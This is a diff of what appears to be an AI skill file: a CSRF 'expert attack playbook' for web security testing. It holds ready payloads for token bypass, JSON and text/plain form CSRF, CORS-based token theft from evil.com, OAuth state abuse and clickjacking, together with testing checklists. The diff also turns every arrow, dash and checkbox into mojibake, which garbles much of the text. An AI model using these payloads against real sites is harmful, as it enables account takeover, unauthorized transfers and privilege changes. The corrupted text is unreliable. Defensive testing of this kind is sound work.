@@ -1,10 +1,11 @@
----
+﻿---
 name: csrf-cross-site-request-forgery
+cwe: [CWE-352]
 description: >-
   CSRF testing playbook. Use when reviewing state-changing web flows, anti-CSRF defenses, SameSite behavior, JSON CSRF, login CSRF, and OAuth state handling.
 ---
 
-# SKILL: CSRF — Cross-Site Request Forgery — Expert Attack Playbook
+# SKILL: CSRF â€” Cross-Site Request Forgery â€” Expert Attack Playbook
 
 > **AI LOAD INSTRUCTION**: Expert CSRF techniques. Covers modern bypass vectors (SameSite gaps, custom header flaws, tokenless bypass patterns), JSON CSRF, multipart CSRF, chaining with XSS. Base models often present only basic CSRF without covering SameSite edge cases and common broken token implementations.
 
@@ -33,11 +34,11 @@ CSRF exploits a victim's active session to perform state-changing requests **fro
 
 **High-value state-changing endpoints**:
 ```
-- Password change         ← account takeover
-- Email change            ← account takeover
-- Add admin / change role ← privilege escalation
-- Bank/payment transfer   ← financial impact
-- OAuth app authorization ← hijack oauth flow
+- Password change         â† account takeover
+- Email change            â† account takeover
+- Add admin / change role â† privilege escalation
+- Bank/payment transfer   â† financial impact
+- OAuth app authorization â† hijack oauth flow
 - Account deletion
 - Two-factor auth disable  
 - SSH key / API key addition
@@ -50,44 +51,44 @@ CSRF exploits a victim's active session to perform state-changing requests **fro
 ## 3. TOKEN BYPASS TECHNIQUES
 
 ### No Token Present
-Simplest case — form simply lacks CSRF token. Check if POST /change-email has any token. If not → trivially exploitable.
+Simplest case â€” form simply lacks CSRF token. Check if POST /change-email has any token. If not â†’ trivially exploitable.
 
 ### Token Not Validated (most common finding!)
 Token exists in request but is never verified server-side:
 ```
-Remove the _csrf_token parameter entirely → does request still succeed?
-→ YES → trivial bypass
+Remove the _csrf_token parameter entirely â†’ does request still succeed?
+â†’ YES â†’ trivial bypass
 ```
 
 ### Token Tied to Session but Not to User
 ```
-Step 1: Log in as UserA → obtain valid CSRF token
-Step 2: Log in as UserB in other browser → obtain UserB CSRF token  
+Step 1: Log in as UserA â†’ obtain valid CSRF token
+Step 2: Log in as UserB in other browser â†’ obtain UserB CSRF token  
 Step 3: Use UserB's CSRF token in UserA's session (attacker controls UserB)
-→ If server validates token exists but doesn't check if it belongs to the session → bypass
+â†’ If server validates token exists but doesn't check if it belongs to the session â†’ bypass
 ```
 
 ### Token in Cookie Only
 When server sets CSRF token as cookie and expects it back in a header/form:
 ```
 Set-Cookie: csrf=ATTACKER_CONTROLLED
-→ If cookie can be set by subdomain (cookie tossing): set cookie to known value
-→ Submit form with known token in header + known token in cookie = bypass
+â†’ If cookie can be set by subdomain (cookie tossing): set cookie to known value
+â†’ Submit form with known token in header + known token in cookie = bypass
 ```
 
 ### Static or Predictable Token
 ```
-→ Same token across all users/sessions
-→ Token = base64(username) or md5(session_id) → reversible
-→ Token = timestamp → predictable
+â†’ Same token across all users/sessions
+â†’ Token = base64(username) or md5(session_id) â†’ reversible
+â†’ Token = timestamp â†’ predictable
 ```
 
 ### Double Submit Cookie Pattern (broken if subdomain trusted)
 ```
 If attacker can write cookies for .target.com from subdomain XSS or cookie tossing:
-→ Set csrf_cookie=CONTROLLED on .target.com
-→ Submit request with X-CSRF-Token: CONTROLLED
-→ Server checks header == cookie → match → bypass
+â†’ Set csrf_cookie=CONTROLLED on .target.com
+â†’ Submit request with X-CSRF-Token: CONTROLLED
+â†’ Server checks header == cookie â†’ match â†’ bypass
 ```
 
 ---
@@ -105,12 +106,12 @@ If attacker can write cookies for .target.com from subdomain XSS or cookie tossi
 
 **Bypass via subdomain XSS (SameSite Lax/Strict)**:
 ```javascript
-// XSS on sub.target.com → same-site origin → SameSite cookies sent!
+// XSS on sub.target.com â†’ same-site origin â†’ SameSite cookies sent!
 // Use XSS as staging point for CSRF
 window.location = 'https://target.com/account/modify?evil=true';
 ```
 
-**SameSite=None** (legacy or explicit): cookies sent everywhere → classic CSRF applies.
+**SameSite=None** (legacy or explicit): cookies sent everywhere â†’ classic CSRF applies.
 
 **Cookie issued recently? Lax exemption:**
 Chrome has a 2-minute exception where Lax cookies ARE sent on cross-site POSTs if the cookie was just set (for OAuth flows). Race window: set cookie, immediately trigger CSRF within 2 minutes.
@@ -147,10 +148,10 @@ Chrome has a 2-minute exception where Lax cookies ARE sent on cross-site POSTs i
 <img src="https://target.com/api/v1/admin/delete-user?id=12345" style="display:none">
 ```
 
-### CSRF with Custom Header (XMLHttpRequest — same-origin only, defeats naive defenses)
-If API requires custom header like `X-CSRF-Token` but also accepts JSON with wildcard CORS — custom headers don't protect if CORS misconfigured:
+### CSRF with Custom Header (XMLHttpRequest â€” same-origin only, defeats naive defenses)
+If API requires custom header like `X-CSRF-Token` but also accepts JSON with wildcard CORS â€” custom headers don't protect if CORS misconfigured:
 ```javascript
-// If Access-Control-Allow-Origin: * with credentials → broken
+// If Access-Control-Allow-Origin: * with credentials â†’ broken
 var xhr = new XMLHttpRequest();
 xhr.open("POST", "https://target.com/api/transfer");
 xhr.setRequestHeader("Content-Type", "application/json");
@@ -162,7 +163,7 @@ xhr.send('{"to":"attacker","amount":1000}');
 
 ## 6. JSON CSRF
 
-When endpoint accepts `Content-Type: application/json` — fetch() with CORS credentials:
+When endpoint accepts `Content-Type: application/json` â€” fetch() with CORS credentials:
 
 ```javascript
 // If CORS allows credentials + the endpoint:
@@ -178,7 +179,7 @@ fetch('https://target.com/api/v1/change-email', {
 **If server only accepts `application/json` but no fetch CORS:**
 Can't do proper JSON CSRF from HTML form (forms can only send `application/x-www-form-urlencoded`, `multipart/form-data`, `text/plain`).
 
-**Trick — Content-Type Downgrade**: If server processes `text/plain` body as JSON:
+**Trick â€” Content-Type Downgrade**: If server processes `text/plain` body as JSON:
 ```html
 <form enctype="text/plain" method="POST" action="https://target.com/api">
   <input name='{"email":"attacker@evil.com","ignore":"' value='"}'>
@@ -216,13 +217,13 @@ xhr.send('confirm=yes&csrf_token=' + token);
 
 ## 9. OAUTH CSRF (STATE PARAMETER MISSING)
 
-OAuth flow without `state` parameter → CSRF on the OAuth authorization:
+OAuth flow without `state` parameter â†’ CSRF on the OAuth authorization:
 
 **Attack**:
 1. Attacker initiates OAuth flow, gets authorization code
 2. Before exchanging code, stops the flow (captures the redirect URL with code)
 3. Sends victim the crafted URL: `https://target.com/oauth/callback?code=ATTACKER_CODE`
-4. Victim's browser exchanges the attacker's code → victim's account linked to attacker's OAuth provider
+4. Victim's browser exchanges the attacker's code â†’ victim's account linked to attacker's OAuth provider
 
 **Impact**: Attacker can log in as victim.
 
@@ -231,17 +232,17 @@ OAuth flow without `state` parameter → CSRF on the OAuth authorization:
 ## 10. CSRF TESTING CHECKLIST
 
 ```
-□ Remove CSRF token entirely → does request succeed?
-□ Change CSRF token to random value → does request succeed?
-□ Use CSRF token from another user's session → does request succeed?
-□ Check if GET version of POST endpoint exists
-□ Check SameSite attribute of session cookie
-□ Test if Content-Type change (json → form → text/plain) still processes
-□ Check CORS policy: does Access-Control-Allow-Credentials: true appear?
-   With wildcard or attacker origin? → exploitable JSON CSRF
-□ Check OAuth flows for missing state parameter
-□ Test referrer-based protection: send request with no Referer header
-□ Test referrer-based protection: spoof subdomain in referer
+â–¡ Remove CSRF token entirely â†’ does request succeed?
+â–¡ Change CSRF token to random value â†’ does request succeed?
+â–¡ Use CSRF token from another user's session â†’ does request succeed?
+â–¡ Check if GET version of POST endpoint exists
+â–¡ Check SameSite attribute of session cookie
+â–¡ Test if Content-Type change (json â†’ form â†’ text/plain) still processes
+â–¡ Check CORS policy: does Access-Control-Allow-Credentials: true appear?
+   With wildcard or attacker origin? â†’ exploitable JSON CSRF
+â–¡ Check OAuth flows for missing state parameter
+â–¡ Test referrer-based protection: send request with no Referer header
+â–¡ Test referrer-based protection: spoof subdomain in referer
 ```
 
 ---
@@ -351,9 +352,9 @@ setTimeout(() => {
 Lax cookies are sent on top-level GET navigations. A redirect chain converts GET into action:
 
 ```text
-1. Attacker page → 302 redirect to https://target.com/transfer?to=attacker&amount=1000
-2. Browser follows redirect as top-level navigation → Lax cookies sent
-3. If target accepts GET for state-changing operations → CSRF succeeds
+1. Attacker page â†’ 302 redirect to https://target.com/transfer?to=attacker&amount=1000
+2. Browser follows redirect as top-level navigation â†’ Lax cookies sent
+3. If target accepts GET for state-changing operations â†’ CSRF succeeds
 ```
 
 ### 13.3 Method override: POST disguised as GET
@@ -372,7 +373,7 @@ X-Method-Override: DELETE
 _method=PUT (Rails, Laravel, Symfony)
 ```
 
-SameSite=Lax allows the GET → framework processes it as POST/DELETE via override → CSRF on "POST-only" endpoints.
+SameSite=Lax allows the GET â†’ framework processes it as POST/DELETE via override â†’ CSRF on "POST-only" endpoints.
 
 ---
 
@@ -396,7 +397,7 @@ Legacy but still relevant for older internal applications.
 
 `fetch()` in `no-cors` mode can send simple requests but cannot set `Content-Type: application/json` (triggers preflight) or read the response.
 
-Workaround — if the server accepts `text/plain` body and parses it as JSON:
+Workaround â€” if the server accepts `text/plain` body and parses it as JSON:
 
 ```javascript
 fetch('https://target.com/api/role', {
@@ -419,7 +420,7 @@ Some backends accept both content types:
 </form>
 ```
 
-If the server processes `role=admin&user_id=123` the same as `{"role":"admin","user_id":123}` → CSRF via plain HTML form without CORS preflight.
+If the server processes `role=admin&user_id=123` the same as `{"role":"admin","user_id":123}` â†’ CSRF via plain HTML form without CORS preflight.
 
 ---
 
@@ -431,8 +432,8 @@ If the server processes `role=admin&user_id=123` the same as `{"role":"admin","u
 1. Target API reflects Origin in Access-Control-Allow-Origin
 2. Access-Control-Allow-Credentials: true
 3. Attacker page sends credentialed fetch() from https://evil.com
-4. Response is readable → CSRF token extracted from response
-5. Second request with valid CSRF token → bypass all CSRF defenses
+4. Response is readable â†’ CSRF token extracted from response
+5. Second request with valid CSRF token â†’ bypass all CSRF defenses
 ```
 
 ```javascript
@@ -451,7 +452,7 @@ fetch('https://target.com/api/profile', {credentials: 'include'})
   });
 ```
 
-### Subdomain XSS → CORS → CSRF
+### Subdomain XSS â†’ CORS â†’ CSRF
 
 If `*.target.com` is in the CORS allowlist and an XSS exists on any subdomain:
 1. Exploit XSS on `blog.target.com`
@@ -466,21 +467,21 @@ If `*.target.com` is in the CORS allowlist and an XSS exists on any subdomain:
 If CSRF tokens are issued before authentication and remain valid after login:
 
 ```text
-1. Attacker visits target.com → receives CSRF token T1
+1. Attacker visits target.com â†’ receives CSRF token T1
 2. Attacker forces victim's browser to use T1:
    a. Cookie tossing from subdomain
    b. CRLF injection to set csrf_cookie
-3. Victim logs in — CSRF token unchanged
-4. Attacker submits CSRF request with known T1 → succeeds
+3. Victim logs in â€” CSRF token unchanged
+4. Attacker submits CSRF request with known T1 â†’ succeeds
 ```
 
 ### Test procedure
 
 ```text
-□ Obtain CSRF token as unauthenticated user
-□ Log in — does the CSRF token change?
-□ If unchanged → token fixation: pre-auth token works post-auth
-□ Use pre-auth token in a CSRF PoC against authenticated endpoint
+â–¡ Obtain CSRF token as unauthenticated user
+â–¡ Log in â€” does the CSRF token change?
+â–¡ If unchanged â†’ token fixation: pre-auth token works post-auth
+â–¡ Use pre-auth token in a CSRF PoC against authenticated endpoint
 ```
 
 ---
@@ -495,7 +496,7 @@ When CSRF protections are solid but `X-Frame-Options` / `frame-ancestors` is mis
 1. Target page is frameable (no X-Frame-Options / CSP frame-ancestors)
 2. Attacker creates transparent iframe overlay
 3. Victim sees attacker content, clicks land on target's action button in hidden iframe
-4. Click originates from same origin (within iframe) — bypasses CSRF tokens
+4. Click originates from same origin (within iframe) â€” bypasses CSRF tokens
 ```
 
 ### PoC template
@@ -520,7 +521,7 @@ When CSRF protections are solid but `X-Frame-Options` / `frame-ancestors` is mis
 ### Defense check
 
 ```text
-□ X-Frame-Options: DENY or SAMEORIGIN header present?
-□ CSP: frame-ancestors 'self' or frame-ancestors 'none'?
-□ If neither → clickjacking possible → CSRF bypass via iframe
+â–¡ X-Frame-Options: DENY or SAMEORIGIN header present?
+â–¡ CSP: frame-ancestors 'self' or frame-ancestors 'none'?
+â–¡ If neither â†’ clickjacking possible â†’ CSRF bypass via iframe
 ```
